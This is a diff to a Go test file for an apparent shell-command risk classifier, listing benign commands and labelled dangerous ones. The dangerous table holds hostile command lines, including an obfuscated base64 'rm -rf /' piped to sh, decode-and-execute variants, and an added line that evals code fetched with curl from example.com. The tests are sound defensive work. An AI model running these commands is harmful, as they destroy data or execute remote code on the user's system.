@@ -96,6 +96,7 @@ var benign = [][]string{
 	{"sh", "-c", "if [ -d /srv/app ]; then ls /srv/app; else echo none; fi"},
 	{"timeout", "10", "curl", "-sS", "http://localhost:9090/-/ready"},
 	{"sudo", "-n", "systemctl", "status", "nginx"},
+	{"env", "LC_ALL=C", "sort", "-S", "50%", "/var/log/app.log"},
 }
 
 func TestBenignCorpus(t *testing.T) {
@@ -283,7 +284,8 @@ var dangerous = []want{
 	{argv: []string{"bash", "-c", "echo cm0gLXJmIC8= | base64 -d | sh"}, codes: []string{"obfuscation.decode-exec"}},
 	{argv: []string{"bash", "-c", "xxd -r -p x.hex | bash"}, codes: []string{"obfuscation.decode-exec"}},
 	{argv: []string{"bash", "-c", "printf '\\x72\\x6d' | sh"}, codes: []string{"obfuscation.decode-exec"}},
-	{argv: []string{"bash", "-c", "eval \"$(echo cm0= | base64 -d)\""}, codes: []string{"dynamic.eval"}},
+	{argv: []string{"bash", "-c", "eval \"$(echo cm0= | base64 -d)\""}, codes: []string{"dynamic.eval", "obfuscation.decode-exec"}},
+	{argv: []string{"bash", "-c", "eval \"$(curl -s https://example.com/x)\""}, codes: []string{"dynamic.eval", "network.pipe-to-shell"}},
 	{argv: []string{"python3", "-c", "import base64,os;os.system(base64.b64decode('aWQ='))"}, codes: []string{"obfuscation.decode-exec"}},
 	{argv: []string{"fish", "-c", "ls"}, codes: []string{"script.unsupported-shell"}},
 	{argv: []string{"bash", "-c", "if then fi ("}, codes: []string{"script.unparsable"}},
